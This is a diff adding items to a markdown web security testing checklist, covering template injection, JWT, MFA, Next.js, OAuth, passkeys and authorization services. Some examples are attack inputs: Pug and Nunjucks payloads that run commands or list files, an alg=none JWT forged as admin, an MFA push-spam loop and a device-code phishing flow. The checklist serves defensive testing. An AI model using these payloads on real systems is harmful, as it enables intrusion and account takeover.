+  *Refs:* wstg: WSTG-INJT-16; asvs: V4.2.3, V4.2.4; cwe: CWE-444; other: https://portswigger.net/research/http2
 
 
 ## IDM
@@ -4139,6 +3390,79 @@
   *Refs:* owasp_top10: A05:2025; wstg: WSTG-INJT-23; asvs: V1.5.2; cheatsheet: Deserialization_Cheat_Sheet; cwe: CWE-502; capec: CAPEC-586  
   *See:* WEB-DESER-001
 
+- [ ] **WEB-INJ-026** Test for SSTI in Node template engines  
+  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find Pug, Nunjucks, Handlebars or EJS templates that concatenate user input into a template string.  
+  *Steps:*
+  1. Submit a probe such as {{7*7}} or
+  2. Read the response and look for the string 49 where the input was echoed.
+  3. For Pug, submit "#{process.mainModule.require('child_process').execSync('id')}" in a non-production lab.
+  4. For Nunjucks, submit "{{range.constructor('return process')().mainModule.require('fs').readdirSync('.')}}".
+  *Example:* `POST /render  body='title={{7*7}}'  and look for 49 in the response`  
+  *Expected:* User input renders as a string, not as a template expression, and probes return the raw text.  
+  *Refs:* cwe: CWE-94, CWE-1336; cheatsheet: Injection_Prevention_Cheat_Sheet; other: https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Template%20Injection
+
+
+## ISO
+
+- [ ] **WEB-ISO-001** Check the server-side resource isolation policy with Fetch Metadata headers  
+  *Severity if fail:* Medium | *Type:* Manual, Code Review | *Level:* ASVS L2  
+  *Objective:* Find a server that serves private resources to any cross-site request because it has no Fetch Metadata policy.  
+  *Steps:*
+  1. Find the filter that reads Sec-Fetch-Site, Sec-Fetch-Mode and Sec-Fetch-Dest.
+  2. Send a request to an authenticated API endpoint with Sec-Fetch-Site set to cross-site. Make sure the server rejects it.
+  3. Send a request with Sec-Fetch-Site set to same-origin, same-site and none. Make sure only intended requests pass.
+  4. Send a cross-site navigation GET request. Make sure the policy allows it only for pages that must be linked.
+  5. Send a cross-site request with Sec-Fetch-Dest set to image, script or iframe to a private resource. Make sure it fails.
+  6. Remove all Sec-Fetch headers. Make sure the fallback rule is deliberate and old browsers are handled.
+  7. If the response depends on a Fetch Metadata header, make sure the Vary header lists it.
+  *Example:* `curl -i https://target/api/profile -H "Cookie: session=<value>" -H "Sec-Fetch-Site: cross-site" -H "Sec-Fetch-Mode: no-cors" -H "Sec-Fetch-Dest: image"`  
+  *Expected:* Cross-site requests for private resources are rejected, cross-site navigations are limited to public pages, and the behavior without the headers is documented. Caches get a Vary header.  
+  *Refs:* owasp_top10: A01:2025; wstg: WSTG-CLNT-09; asvs: V3.5.8; cheatsheet: XS_Leaks_Cheat_Sheet; cwe: CWE-203, CWE-200; capec: CAPEC-462; other: W3C Fetch Metadata Request Headers: https://www.w3.org/TR/fetch-metadata/  
+  *See:* WEB-XSLEAK-001, WEB-CSRF-001
+
+- [ ] **WEB-ISO-002** Check Cross-Origin-Resource-Policy on private and public resources  
+  *Severity if fail:* Medium | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find private images, scripts and documents that other sites can load and measure because the response has no Cross-Origin-Resource-Policy header.  
+  *Steps:*
+  1. List resources that need a login, such as images, scripts, JSON and downloads.
+  2. Request each resource and look for the Cross-Origin-Resource-Policy header.
+  3. Make sure private resources use same-origin, or same-site when sibling sites need them.
+  4. Make sure cross-origin is used only for resources that other sites must embed.
+  5. Load a private resource from a page on another origin with an img or script tag. Make sure the browser blocks it.
+  *Example:* `curl -sI https://target/avatars/me.png -H "Cookie: session=<value>" | grep -i cross-origin-resource-policy; <img src="https://target/avatars/me.png"> on https://attacker.test`  
+  *Expected:* Private resources send Cross-Origin-Resource-Policy with same-origin or same-site. A page on another origin cannot load them.  
+  *Refs:* owasp_top10: A01:2025; wstg: WSTG-CLNT-09; asvs: V3.5.8; cheatsheet: XS_Leaks_Cheat_Sheet; cwe: CWE-200; capec: CAPEC-462  
+  *See:* WEB-XSLEAK-001, WEB-CLIENT-014
+
+- [ ] **WEB-ISO-003** Check cache controls on resources that show user state  
+  *Severity if fail:* Low | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find resources whose cache state tells another site if a user visited a page or holds a role.  
+  *Steps:*
+  1. List resources that only some users can load, such as admin images, scripts and styles.
+  2. Load a resource as the high-role user. Look at the Cache-Control header of the response.
+  3. Make sure the response uses Cache-Control with no-store. Or make sure the URL holds an unpredictable token for each user.
+  4. Make sure the token is long and the server checks it.
+  5. On a test page, load the resource and measure the load time. Look for a difference between a cached and a fresh load.
+  *Example:* `curl -sI https://target/static/admin-panel.css -H "Cookie: session=<admin>" | grep -i cache-control; performance.getEntriesByName(url)[0].duration on the test page`  
+  *Expected:* Role-specific resources use no-store or a per-user unpredictable URL. A test page cannot tell from load time if the resource was cached.  
+  *Refs:* owasp_top10: A01:2025; wstg: WSTG-CLNT-09; cheatsheet: XS_Leaks_Cheat_Sheet; cwe: CWE-524, CWE-203; capec: CAPEC-462  
+  *See:* WEB-XSLEAK-001
+
+- [ ] **WEB-ISO-004** Check SameSite cookies against same-site sibling origins  
+  *Severity if fail:* Medium | *Type:* Manual, Config Review | *Level:* ASVS L2  
+  *Objective:* Find sessions that a sibling subdomain or a shared public suffix site can still reach because SameSite is not a full origin boundary.  
+  *Steps:*
+  1. List all sibling subdomains. Find those that host user content, third-party services or old applications.
+  2. Make sure the application is not hosted on a shared suffix such as github.io, where other tenants are cross-site.
+  3. Read the SameSite value of each session cookie. Make sure it is Lax or Strict.
+  4. From a page on a sibling subdomain, send a state-changing request to the main application. Look for acceptance.
+  5. Make sure origin checks and CSRF tokens still run for same-site requests.
+  *Example:* `curl -sI https://target/login | grep -i set-cookie; fetch("https://app.example.com/api/delete",{method:"POST",credentials:"include"}) from https://blog.example.com`  
+  *Expected:* Session cookies use SameSite Lax or Strict. Same-site sibling origins get no extra trust, and CSRF and origin checks stay on for them.  
+  *Refs:* owasp_top10: A01:2025; wstg: WSTG-CLNT-09; asvs: V3.3.2; cheatsheet: XS_Leaks_Cheat_Sheet; cwe: CWE-1275  
+  *See:* WEB-SESS-009
+
 
 ## JWT
 
@@ -4308,6 +3632,82 @@
   *Example:* `jwt_tool <JWE> ; grep -rn 'zip' src/ | grep -i jwe`  
   *Expected:* Only allowlisted alg and enc pairs are used. Keys are bound to one algorithm and claims are not compressed.  
   *Refs:* cheatsheet: JSON_Web_Token_Cheat_Sheet; cwe: CWE-327, CWE-326
+
+- [ ] **WEB-JWT-015** Test JWT signature rejects alg=none and foreign kid paths  
+  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find JWT validators that honour alg=none or read a kid value from the token for key lookup.  
+  *Steps:*
+  1. Decode a session JWT and rebuild it with alg set to none and an empty signature.
+  2. Send the token in the Authorization header and read the response status.
+  3. Rebuild the token with kid set to /dev/null or a traversal path and sign with 'AAAA'.
+  4. Send both tokens and record the server reaction and any key-load error leak.
+  *Example:* `python3 -c 'import jwt,sys; print(jwt.encode({"sub":"admin"}, None, algorithm="none"))'`  
+  *Expected:* The server refuses alg=none, refuses attacker-chosen kid paths, and returns a generic 401.  
+  *Refs:* wstg: WSTG-SESS-10; asvs: V9.1.2, V9.1.3, V9.2.3; cwe: CWE-347, CWE-345; cheatsheet: JSON_Web_Token_Cheat_Sheet; other: https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/JSON%20Web%20Token
+
+
+## LEGACY
+
+- [ ] **WEB-LEGACY-001** Check the inventory and risk assessment of legacy applications  
+  *Severity if fail:* Medium | *Type:* Manual  
+  *Objective:* Finds unknown or unassessed legacy applications that keep running.  
+  *Steps:*
+  1. Ask for the inventory of legacy applications.
+  2. Make sure each entry has the version, production date, configuration, owner and end-of-life status.
+  3. Make sure each entry has a risk assessment and a threat model.
+  4. Make sure the assessment states the data handled, known vulnerabilities, business impact and pivot risk.
+  *Example:* `Asset inventory export; compare with network scan results`  
+  *Expected:* Every legacy application is in the inventory with version, owner and a current risk assessment.  
+  *Refs:* cheatsheet: Legacy_Application_Management_Cheat_Sheet; cwe: CWE-1104; nist_800_53: CM-8, RA-3
+
+- [ ] **WEB-LEGACY-002** Check access restrictions around a legacy application  
+  *Severity if fail:* High | *Type:* Config Review, Manual  
+  *Objective:* Finds legacy applications that anyone on the network can reach or use with high-risk features.  
+  *Steps:*
+  1. Find the network location of the application. Make sure it sits in a restricted subnet.
+  2. Make sure IP allow-lists or a gateway limit who can connect.
+  3. Scan the hosts. Make sure only needed ports are open.
+  4. Make sure only authenticated users can use it, by the application or by an IdP.
+  5. Make sure high-risk features are off for users who do not need them.
+  *Example:* `nmap -sV -p- HOST; curl -i https://HOST/ without credentials`  
+  *Expected:* Only needed ports are open and only allowed users and networks reach the application. Unused risky features are off.  
+  *Refs:* cheatsheet: Legacy_Application_Management_Cheat_Sheet; cwe: CWE-284, CWE-306; nist_800_53: AC-6, SC-7
+
+- [ ] **WEB-LEGACY-003** Check scanning, patching and compensating controls for legacy applications  
+  *Severity if fail:* High | *Type:* Config Review, Manual  
+  *Objective:* Finds legacy applications with known vulnerabilities and no plan to patch or contain them.  
+  *Steps:*
+  1. Make sure a vulnerability scan of the application and its hosts runs on a schedule.
+  2. Take the last scan results. Make sure each finding has a patch or a recorded compensating control.
+  3. Make sure patch priority uses the risk of the application.
+  4. For findings with no patch, make sure the control, an owner and a review date exist.
+  *Example:* `nessus or qualys scan report; patch ticket history`  
+  *Expected:* Scans run regularly. Each finding has a patch or a compensating control with an owner and a review date.  
+  *Refs:* cheatsheet: Legacy_Application_Management_Cheat_Sheet; cwe: CWE-1104; nist_800_53: RA-5, SI-2
+
+- [ ] **WEB-LEGACY-004** Check monitoring and incident response for legacy applications  
+  *Severity if fail:* Medium | *Type:* Config Review, Manual  
+  *Objective:* Finds legacy applications whose attacks go unseen because logs do not reach the security tools.  
+  *Steps:*
+  1. Find how application logs reach the security monitoring system.
+  2. If the format is not supported, look for a converter or a script that reports indicators of compromise.
+  3. Make sure network traffic of the legacy environment is monitored for anomalies.
+  4. Make sure the incident response plan lists the legacy application as a priority system.
+  *Example:* `SIEM search for the legacy host; incident response plan`  
+  *Expected:* Legacy logs or indicator reports reach the monitoring system. The incident response plan names the system as a priority.  
+  *Refs:* cheatsheet: Legacy_Application_Management_Cheat_Sheet; cwe: CWE-778; nist_800_53: SI-4, IR-4
+
+- [ ] **WEB-LEGACY-005** Check the maintainability and migration plan of legacy applications  
+  *Severity if fail:* Low | *Type:* Manual  
+  *Objective:* Finds legacy applications that nobody can fix or replace.  
+  *Steps:*
+  1. Ask who can troubleshoot and reconfigure the application. Make sure at least two people can.
+  2. Make sure troubleshooting guides exist for common failures.
+  3. Read the migration plan. Make sure it has steps, an expected completion date and an owner.
+  4. Make sure the plan covers budget, expertise and urgency from the risk profile.
+  *Example:* `Runbooks; migration plan document`  
+  *Expected:* More than one person can maintain the application. A migration plan with steps, date and owner exists.  
+  *Refs:* cheatsheet: Legacy_Application_Management_Cheat_Sheet; cwe: CWE-1104
 
 
 ## LOG
@@ -4694,6 +4094,125 @@
   *Expected:* The number of codes per account and per time is limited. A new code replaces the old one.  
   *Refs:* wstg: WSTG-ATHN-11; cheatsheet: Multifactor_Authentication_Cheat_Sheet; cwe: CWE-770, CWE-799
 
+- [ ] **WEB-MFA-019** Test MFA push notifications rate-limit repeated requests  
+  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find flows that send unlimited push prompts to a user after a valid first factor.  
+  *Steps:*
+  1. Log in with a valid first factor on a test account and intercept the push trigger.
+  2. Replay the push-trigger request ten times within one minute.
+  3. Read each response for a rate-limit status such as 429 or an explicit cooldown field.
+  4. Check the account audit log for a lockout event after the burst.
+  *Example:* `for i in $(seq 1 10); do curl -i -b sess.jar -X POST https://target/mfa/push-request; sleep 1; done`  
+  *Expected:* The server returns 429 after a small number of push triggers and records a security event.  
+  *Refs:* wstg: WSTG-ATHN-11; asvs: V6.6.4; cwe: CWE-770, CWE-308; cheatsheet: Multifactor_Authentication_Cheat_Sheet
+
+
+## MFE
+
+- [ ] **WEB-MFE-001** Test micro-frontend iframe sandbox and message sender checks  
+  *Severity if fail:* High | *Type:* Manual, Code Review | *Level:* ASVS L2  
+  *Objective:* Find embedded features that run with the privileges of the host page or accept messages from a wrong sender.  
+  *Steps:*
+  1. List the micro-frontends and how the host loads each one: script, component or iframe.
+  2. Look at the iframe sandbox attribute of each less-trusted feature.
+  3. Make sure allow-scripts and allow-same-origin are not both set for a same-origin frame.
+  4. Send a message from another frame of the same origin and from a sandboxed frame with origin null.
+  5. Make sure the receiver checks event.origin, event.source and the message type and fields.
+  6. Make sure a message cannot start a privileged action without a server-side check.
+  *Example:* `DevTools console: frames[1].postMessage({type:"setRole",role:"admin"},"*"); grep the bundle for addEventListener("message"`  
+  *Expected:* Less-trusted features run in sandboxed frames on a separate origin. Receivers check the exact origin, the source window and the message contract, and do not trust null.  
+  *Refs:* owasp_top10: A06:2025, A01:2025; cheatsheet: Micro_Frontend_Security_Cheat_Sheet, Web_Frontend_Security_Cheat_Sheet; asvs: V3.5.5; cwe: CWE-346, CWE-79
+
+- [ ] **WEB-MFE-002** Review how the host loads remote micro-frontend code  
+  *Severity if fail:* High | *Type:* Config Review, Code Review | *Level:* ASVS L2  
+  *Objective:* Find remote code loading where an attacker or a compromised remote can change the running host application.  
+  *Steps:*
+  1. List all remote entry URLs and the place where each URL is set.
+  2. Make sure the URLs come from host configuration and not from a query parameter or user input.
+  3. Make sure each remote uses HTTPS and an immutable, reviewed release.
+  4. Make sure Subresource Integrity covers the entry script and the dynamic chunks.
+  5. Make sure the Content-Security-Policy allows only the approved remote origins.
+  6. Make sure the shell and each remote have separate deployment credentials.
+  *Example:* `grep -R "remoteEntry" dist/; check webpack ModuleFederation config; curl -sI of the Content-Security-Policy header`  
+  *Expected:* Only approved HTTPS remotes at fixed releases load. Integrity and CSP controls cover the dynamic chunks. Deployment credentials are separate.  
+  *Refs:* owasp_top10: A03:2025, A08:2025; cheatsheet: Micro_Frontend_Security_Cheat_Sheet; asvs: V3.6.1; cwe: CWE-829, CWE-494; other: OWASP DevGuide web app checklist: 02-frameworks-libraries.md
+
+
+## NODE
+
+- [ ] **WEB-NODE-001** Call Next.js Server Actions and route handlers directly without the page  
+  *Severity if fail:* High | *Type:* Manual, Code Review | *Level:* ASVS L2  
+  *Objective:* Find Server Actions, Route Handlers and Draft Mode handlers that skip authentication or object checks because only the page checks them.  
+  *Steps:*
+  1. List Server Actions, Route Handlers, Pages API Routes and Draft Mode handlers from the route and source tree.
+  2. Mark each entry point as public or protected.
+  3. Send a POST request to each protected action without a session and without loading the page first.
+  4. Send the same request with a session of a user who does not own the object or tenant.
+  5. Change a user or tenant identifier in the arguments. Make sure the server does not accept it as proof of permission.
+  6. Send a request with a foreign Origin header to a Server Action. Make sure the request fails.
+  7. Call each Draft Mode handler without credentials. Make sure no __prerender_bypass cookie is set.
+  *Example:* `curl -i -X POST https://target/dashboard -H "Next-Action: <action-id>" -H "Content-Type: text/plain;charset=UTF-8" -d "[\"other-user-id\"]"; curl -i https://target/api/draft`  
+  *Expected:* Each protected entry point denies unauthenticated, wrong-owner and wrong-tenant requests by itself. Foreign origins fail, and Draft Mode needs authentication.  
+  *Refs:* owasp_top10: A01:2025; wstg: WSTG-ATHZ-02; asvs: V8.2.1, V8.2.2; cheatsheet: Nextjs_Security_Cheat_Sheet; cwe: CWE-862, CWE-639; capec: CAPEC-1; other: Next.js authentication guide: https://nextjs.org/docs/app/guides/authentication  
+  *See:* WEB-AUTHZ-009
+
+- [ ] **WEB-NODE-002** Check that authorization does not rely on Next.js Proxy or middleware alone  
+  *Severity if fail:* Critical | *Type:* Manual, Code Review | *Level:* ASVS L2  
+  *Objective:* Find protected routes that become open when the Proxy matcher misses a route or the middleware is bypassed.  
+  *Steps:*
+  1. Read the Proxy or middleware matcher. List the protected route families it does not match.
+  2. Request each unmatched protected route without a session. Make sure the handler or data layer denies it.
+  3. Look at the data access code. Make sure it checks authorization before it reads protected data.
+  4. Make sure the Next.js version is a patched release for CVE-2025-29927.
+  *Example:* `curl -i https://target/admin/users; grep -n "matcher" proxy.ts middleware.ts`  
+  *Expected:* Every protected path is denied when the Proxy or middleware is skipped. The Proxy only redirects early, and the framework version is patched.  
+  *Refs:* owasp_top10: A01:2025; wstg: WSTG-ATHZ-02; asvs: V8.2.1; cheatsheet: Nextjs_Security_Cheat_Sheet; cwe: CWE-862; capec: CAPEC-1; other: CVE-2025-29927 advisory: https://github.com/vercel/next.js/security/advisories/GHSA-f82v-jwr5-mffw  
+  *See:* WEB-AUTHZ-009
+
+- [ ] **WEB-NODE-003** Look for server-only data sent to the browser in Next.js responses  
+  *Severity if fail:* High | *Type:* Manual, Code Review | *Level:* ASVS L2  
+  *Objective:* Find secrets, internal fields and full database records that the server passes to Client Components, page props or action results.  
+  *Steps:*
+  1. Open the rendered HTML of each page. Search for fields that must stay on the server.
+  2. Look at the React Server Component payloads, Pages Router data responses and Server Action responses.
+  3. Search the client JavaScript for values from NEXT_PUBLIC_ variables. Make sure each one is public on purpose.
+  4. Review the code that passes data to Client Components. Make sure it builds a narrow DTO and does not pass ORM records or session objects.
+  5. Request the production site for .map files. Make sure source maps are off unless the owner accepted the exposure.
+  6. Make sure the production service runs the optimized build and not next dev.
+  *Example:* `curl -s https://target/page | grep -oE "(password|token|secret|apiKey)[^,]{0,60}"; curl -sI https://target/_next/static/chunks/main.js.map; grep -rn "NEXT_PUBLIC_" .env*`  
+  *Expected:* Responses hold only fields the user may see. No secret is in client code, no source map is public, and the production server is not in development mode.  
+  *Refs:* owasp_top10: A02:2025; wstg: WSTG-CONF-02; asvs: V13.4.2, V13.4.7; cheatsheet: Nextjs_Security_Cheat_Sheet; cwe: CWE-200, CWE-540
+
+- [ ] **WEB-NODE-004** Test Next.js cache entries for cross-user and cross-tenant reuse  
+  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find cached data that one user or tenant fills and another user or tenant reads.  
+  *Steps:*
+  1. List cached functions, ISR pages, getStaticProps pages and shared CDN rules. Note the audience of each one.
+  2. Fill the cache as identity A. Request the same route and object identifiers as identity B.
+  3. Change a role or tenant membership. Request the route again and look for old data.
+  4. Look at the Cache-Control header of each getServerSideProps response with personal data. Make sure it is not shared.
+  5. Make sure no cache key holds a raw cookie or bearer token.
+  6. Call the revalidation handlers without credentials. Make sure they fail.
+  *Example:* `curl -s -H "Cookie: session=<A>" https://target/account/42; curl -s -H "Cookie: session=<B>" https://target/account/42; curl -sI https://target/account/42 | grep -i cache-control`  
+  *Expected:* Identity B never receives data of identity A. Each cache key holds only verified dimensions, permission changes take effect, and invalidation needs authorization.  
+  *Refs:* owasp_top10: A01:2025; wstg: WSTG-ATHZ-04; asvs: V14.2.5; cheatsheet: Nextjs_Security_Cheat_Sheet; cwe: CWE-524, CWE-639  
+  *See:* WEB-CACHE-002
+
+- [ ] **WEB-NODE-005** Test Node.js request size limits and event-loop blocking  
+  *Severity if fail:* Medium | *Type:* Manual, Code Review | *Level:* ASVS L2  
+  *Objective:* Find a Node.js server that large bodies or CPU-heavy requests can make unresponsive.  
+  *Steps:*
+  1. Find the body parser settings. Make sure the JSON and URL-encoded parsers have a size limit.
+  2. Send a JSON body larger than the limit. Make sure the server returns a client error.
+  3. Send a large body with a changed Content-Type header. Make sure the server still applies a limit.
+  4. Look in the handlers for long synchronous work, such as large JSON parsing, sync crypto and unsafe regular expressions.
+  5. Send one slow request. At the same time, send a health check and measure the latency.
+  6. Make sure the server returns 503 or sheds load when the event loop is too slow.
+  *Example:* `curl -s -o /dev/null -w "%{http_code}\n" -X POST https://target/api -H "Content-Type: application/json" --data-binary @big.json; autocannon -c 20 -d 15 https://target/slow-route; clinic doctor -- node server.js`  
+  *Expected:* Oversize bodies get a 413 response for every Content-Type. Slow requests do not block other requests, and the server sheds load when it is too busy.  
+  *Refs:* owasp_top10: A06:2025; asvs: V15.2.2, V2.4.1; cheatsheet: Nodejs_Security_Cheat_Sheet; cwe: CWE-400, CWE-770, CWE-1333; capec: CAPEC-125, CAPEC-492  
+  *See:* API-RES-003
+
 
 ## OAUTH
 
@@ -5066,6 +4585,217 @@
   *Expected:* Public clients have no secret. Tokens are not stored in local storage. Injected tokens are rejected.  
   *Refs:* wstg: WSTG-ATHZ-05; cheatsheet: OAuth2_Cheat_Sheet; cwe: CWE-798, CWE-922
 
+- [ ] **WEB-OAUTH-033** Test the OAuth authorization endpoint requires PKCE S256  
+  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find authorization servers that accept missing or plain code_challenge on public clients.  
+  *Steps:*
+  1. Start the code flow on a public client and drop the code_challenge parameter.
+  2. Check the server returns an error such as invalid_request before any login prompt.
+  3. Repeat with code_challenge set and code_challenge_method=plain and read the response.
+  4. Exchange the code at /token without a code_verifier and read the error body.
+  *Example:* `curl 'https://as.example/authorize?response_type=code&client_id=app&code_challenge_method=plain&code_challenge=abc&redirect_uri=https://cb.example/'`  
+  *Expected:* The server refuses missing code_challenge, refuses plain, and refuses token exchange without code_verifier.  
+  *Refs:* wstg: WSTG-ATHZ-05; asvs: V10.2.1, V10.4.6; cwe: CWE-287, CWE-345; cheatsheet: OAuth2_Cheat_Sheet
+
+- [ ] **WEB-OAUTH-034** Test the OAuth device authorization grant against phishing  
+  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find device grant flows that accept any user_code without device binding or user warning.  
+  *Steps:*
+  1. Request a device_code on attacker infrastructure and record the user_code.
+  2. Send the user_code to a test victim and have the victim approve it on the real portal.
+  3. Poll /token with the attacker device_code and read the returned access_token.
+  4. Check the consent screen names the real application and warns about untrusted devices.
+  *Example:* `curl -X POST https://as.example/oauth/device_authorization -d 'client_id=app&scope=mail.read'`  
+  *Expected:* The consent screen names the client and the device, warns the user, and short-lived user_code plus rate limit keep approvals safe.  
+  *Refs:* wstg: WSTG-ATHZ-05; cwe: CWE-287, CWE-346; cheatsheet: OAuth2_Cheat_Sheet; other: https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/OAuth%20Misconfiguration
+
+
+## PASSKEY
+
+- [ ] **WEB-PASSKEY-001** Test passkey registration for account binding and recent authentication  
+  *Severity if fail:* High | *Type:* Manual  
+  *Objective:* Find passkey enrollment that lets an attacker add a credential to the account of a victim.  
+  *Steps:*
+  1. Add a passkey with a long-lived session and make sure the application asks for recent re-authentication.
+  2. Start registration as user A and send the response from user B.
+  3. Change the user ID or account value in the registration request.
+  4. Send the registration request from another site and make sure CSRF checks block it.
+  5. Look for rate limits and a notice to the user after enrollment.
+  *Example:* `Burp: intercept POST /webauthn/register/finish and change the userId; replay the options request without a fresh login`  
+  *Expected:* The server asks for recent authentication, uses the account from its own ceremony state and ignores an account identifier from the client. The user gets a notice.  
+  *Refs:* owasp_top10: A07:2025; cheatsheet: Passkey_Security_Cheat_Sheet; cwe: CWE-287, CWE-306; wstg: WSTG-ATHN-04; other: OWASP DevGuide web app checklist: 06-digital-identity.md
+
+- [ ] **WEB-PASSKEY-002** Test WebAuthn ceremony checks for challenge, origin and user verification  
+  *Severity if fail:* High | *Type:* Manual  
+  *Objective:* Find a relying party that accepts a replayed, forged or wrong-scope passkey response.  
+  *Steps:*
+  1. Capture a valid registration and a valid sign-in response with a virtual authenticator.
+  2. Replay the sign-in response and make sure the server rejects the used challenge.
+  3. Wait until the challenge expires and send the response.
+  4. Change the type, the origin and the RP ID hash in the client data and send it again.
+  5. Use a registration challenge in a sign-in and a challenge of one account for another account.
+  6. Clear the user verification flag where the policy needs it.
+  *Example:* `Chrome DevTools WebAuthn panel (virtual authenticator); Burp Repeater on /webauthn/authenticate/finish`  
+  *Expected:* The server accepts only an unused and unexpired challenge of the right ceremony and account. Type, origin, RP ID and flags must match the policy. A used response fails.  
+  *Refs:* owasp_top10: A07:2025; cheatsheet: Passkey_Security_Cheat_Sheet; cwe: CWE-294, CWE-287; wstg: WSTG-ATHN-04
+
+- [ ] **WEB-PASSKEY-003** Test passkey management, revocation and the last credential  
+  *Severity if fail:* Medium | *Type:* Manual  
+  *Objective:* Find credential management that allows silent changes or leaves a revoked passkey valid.  
+  *Steps:*
+  1. Open the passkey management page and look at the data shown, such as name and last use.
+  2. Remove a passkey and use it to sign in again.
+  3. Try to add or remove a passkey without recent re-authentication.
+  4. Try to remove the last sign-in method.
+  5. Make sure the user gets a notice when a passkey is added or removed.
+  6. Look at the audit log for enrollment, use and revocation events.
+  *Example:* `Virtual authenticator in Chrome DevTools; sign in with a removed credential ID`  
+  *Expected:* A removed passkey stops working at once. Changes need recent authentication, send a notice, and are logged. The last method cannot be removed without a safe recovery path.  
+  *Refs:* owasp_top10: A07:2025; cheatsheet: Passkey_Security_Cheat_Sheet; cwe: CWE-287; wstg: WSTG-ATHN-07; other: OWASP DevGuide web app checklist: 06-digital-identity.md
+
+- [ ] **WEB-PASSKEY-004** Test account recovery and fallback paths for bypass of passkey login  
+  *Severity if fail:* High | *Type:* Manual  
+  *Objective:* Find recovery or fallback methods that are weaker than the passkey and let an attacker take over the account.  
+  *Steps:*
+  1. List all recovery and fallback methods for an account with a passkey.
+  2. Fail a passkey sign-in and look for a silent fallback to a password, SMS or email code.
+  3. Start recovery with only email access and look at what the user gets.
+  4. Make sure recovery codes are single-use and hashed, and that the user can create new ones.
+  5. After recovery, look at the sessions and the old credentials, and make sure the user gets a notice.
+  *Example:* `Use the forgot password and lost device flows with a test mailbox; compare the steps with the passkey sign-in`  
+  *Expected:* Recovery is not weaker than the passkey for high-risk accounts. Recovery codes work once. Recovery ends old sessions and the user gets a notice.  
+  *Refs:* owasp_top10: A07:2025; cheatsheet: Passkey_Security_Cheat_Sheet; cwe: CWE-640, CWE-287; wstg: WSTG-ATHN-10, WSTG-ATHN-09; other: OWASP DevGuide web app checklist: 06-digital-identity.md
+
+
+## PAY
+
+- [ ] **WEB-PAY-001** Test payment gateway return and callback handling for spoofing  
+  *Severity if fail:* High | *Type:* Manual  
+  *Objective:* Find checkout flows that mark an order as paid because of a forged return URL or callback.  
+  *Steps:*
+  1. Find the return URL and the callback URL that the gateway uses.
+  2. Call the return URL with a changed status, amount and order ID.
+  3. Send a callback with no signature and with a wrong signature.
+  4. Send a valid callback twice and look for a second fulfillment.
+  5. Send a callback with a different amount or currency than the order.
+  6. Check that the server asks the gateway API for the payment status before it fulfills the order.
+  7. Check that the server calculates the order total again from trusted data.
+  *Example:* `curl "https://target/checkout/return?order=1001&status=paid&amount=0.01"; replay the gateway callback with curl --data-binary`  
+  *Expected:* Only a verified server-to-server callback with matching order, amount and currency completes an order. Return URL values are not trusted. A repeated callback has no second effect.  
+  *Refs:* owasp_top10: A06:2025, A08:2025; cheatsheet: Third_Party_Payment_Gateway_Integration_Cheat_Sheet; wstg: WSTG-BUSL-10; cwe: CWE-345, CWE-602; other: OWASP DevGuide web app checklist: 05-validate-inputs.md
+
+
+## PDP
+
+- [ ] **WEB-PDP-001** Test that policy decision errors and timeouts deny access  
+  *Severity if fail:* High | *Type:* Manual, Config Review | *Level:* ASVS L2  
+  *Objective:* Find enforcement points that allow a request when the policy decision service fails, times out or returns unusable output.  
+  *Steps:*
+  1. Find the enforcement points and the policy decision service that each one calls.
+  2. Stop the decision service or block the network path to it, in a test environment.
+  3. Send requests to protected operations and look at the result.
+  4. Return a slow, empty or malformed answer from a decision service test double.
+  5. Send a batch decision request with one missing item result and look at that item.
+  6. Look for a gateway setting that allows traffic when authorization fails.
+  *Example:* `Block the PDP port with iptables; curl -i https://target/api/admin/users; check Envoy ext_authz failure_mode_allow`  
+  *Expected:* Every protected operation is denied when a valid decision is not available. A missing or invalid item in a batch is denied.  
+  *Refs:* owasp_top10: A01:2025, A10:2025; cheatsheet: Authorization_Patterns_Cheat_Sheet, Authorization_Decisions_And_Output_Handling_Cheat_Sheet; asvs: V8.1.1; cwe: CWE-636, CWE-862; other: OWASP DevGuide web app checklist: 07-access-controls.md
+
+- [ ] **WEB-PDP-002** Test list, search, export and count paths for authorization filters  
+  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find collection endpoints that return or count objects that the user may not access, even when single-object reads are safe.  
+  *Steps:*
+  1. List the endpoints that return collections: list, search, export, count and aggregate.
+  2. Call each endpoint as a low-privilege user and as a user of another tenant.
+  3. Compare the returned items, the total count and the facets with the allowed items.
+  4. Add filter and sort parameters with unusual operators and field names.
+  5. Use a returned identifier in an update or delete request.
+  6. Stop the policy service and look at the collection result: a missing filter must not mean all items.
+  *Example:* `curl -H "Authorization: Bearer <userB>" "https://target/api/orders?limit=1000&sort=-created"; GET /api/orders/count; GET /api/orders/export.csv`  
+  *Expected:* Collection paths return and count only the objects that the user may access. Unsupported filters and missing policy output are denied. A listed item does not authorize later changes.  
+  *Refs:* owasp_top10: A01:2025; cheatsheet: Authorization_Decisions_And_Output_Handling_Cheat_Sheet; wstg: WSTG-ATHZ-04; asvs: V8.2.2; cwe: CWE-639, CWE-285
+
+- [ ] **WEB-PDP-003** Review how authorization policy and data reach the decision points  
+  *Severity if fail:* High | *Type:* Config Review, Manual | *Level:* ASVS L3  
+  *Objective:* Find policy distribution that lets old rules stay active, accepts unsigned policy or leaves decision APIs open.  
+  *Steps:*
+  1. Find who may change each policy and attribute, and the maximum delay for a change to take effect.
+  2. Change a role or revoke a permission and measure the time until each decision point denies access.
+  3. Look for signature checks on policy bundles before activation.
+  4. Try to load an unsigned or old policy bundle in a test environment.
+  5. Make sure the decision and policy administration APIs need authentication and tenant scope.
+  6. Make sure a decision point with missing or old data denies the affected operations.
+  *Example:* `opa run --server --verification-key key.pem ...; curl http://pdp:8181/v1/policies without credentials`  
